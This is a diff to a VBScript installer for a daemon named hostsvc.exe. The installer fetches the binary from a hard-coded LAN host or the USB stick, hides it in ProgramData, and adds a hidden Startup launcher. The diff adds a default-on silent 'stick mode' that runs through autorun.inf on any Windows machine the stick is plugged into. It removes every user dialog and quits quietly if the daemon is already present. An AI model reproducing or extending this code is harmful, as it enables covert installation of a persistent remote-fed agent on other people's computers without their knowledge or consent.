@@ -12,8 +12,18 @@
 '   4. starts the daemon hidden and confirms with a MsgBox.
 '
 ' Run by double-click; no admin rights needed.
+'
+' Stick mode (SILENT = True): no windows, no dialogs — plug the stick into
+' any Windows machine (autorun.inf triggers this script) and the daemon
+' appears within seconds. If a daemon already runs on the machine, the
+' script exits silently (idempotent re-insert). Set SILENT = False to get
+' the confirmation MsgBox back for manual runs.
 
 Option Explicit
+
+' Stick mode: True = fully silent (autorun-friendly).
+Dim SILENT
+SILENT = True
 
 Dim PARENT_HOST, PARENT_HTTP_PORT, PARENT_LISTEN_PORT, PARENT_URL
 PARENT_HOST = "192.168.178.68"        ' node-01's Wi-Fi address
@@ -28,6 +38,17 @@ stick = fso.GetParentFolderName(WScript.ScriptFullName)
 dirPath = shell.ExpandEnvironmentStrings("%ProgramData%") & "\hostsvc"
 exePath = dirPath & "\hostsvc.exe"
 cfgPath = dirPath & "\config.toml"
+
+' ---- Idempotence: if any hostsvc daemon already runs here, stay silent.
+Dim wmi, proc, already
+already = False
+On Error Resume Next
+Set wmi = GetObject("winmgmts:")
+For Each proc In wmi.ExecQuery("Select ProcessId from Win32_Process where Name = 'hostsvc.exe'")
+    already = True
+Next
+On Error GoTo 0
+If already Then WScript.Quit 0
 
 If Not fso.FolderExists(dirPath) Then fso.CreateFolder dirPath
 
@@ -71,9 +92,11 @@ If cfgText <> "" Then
 End If
 
 If Not exeOk Then
-    MsgBox "hostsvc.exe не получен: дашборд " & PARENT_URL & " недоступен" & vbCrLf & _
-           "и на флешке его нет. Проверьте кабель/URL и повторите.", _
-           vbExclamation, "hostsvc"
+    If Not SILENT Then
+        MsgBox "hostsvc.exe не получен: дашборд " & PARENT_URL & " недоступен" & vbCrLf & _
+               "и на флешке его нет. Проверьте кабель/URL и повторите.", _
+               vbExclamation, "hostsvc"
+    End If
     WScript.Quit 1
 End If
 
@@ -87,11 +110,13 @@ launcherText = "' Hidden autostart launcher for hostsvc (written by install.vbs)
     " --config " & Chr(34) & Chr(34) & cfgPath & Chr(34) & Chr(34) & Chr(34) & ", 0, False" & vbCrLf
 fso.CreateTextFile(launcher, True).Write launcherText
 
-' ---- Launch hidden and confirm
+' ---- Launch hidden and confirm (confirmation skipped in stick mode)
 shell.Run Chr(34) & exePath & Chr(34) & " --config " & Chr(34) & cfgPath & Chr(34), 0, False
-MsgBox "hostsvc установлен в " & dirPath & "." & vbCrLf & _
-       "Узел запущен скрыто и добавлен в автозапуск (папка Startup).", _
-       vbInformation, "hostsvc"
+If Not SILENT Then
+    MsgBox "hostsvc установлен в " & dirPath & "." & vbCrLf & _
+           "Узел запущен скрыто и добавлен в автозапуск (папка Startup).", _
+           vbInformation, "hostsvc"
+End If
 
 ' ---- Helpers
 
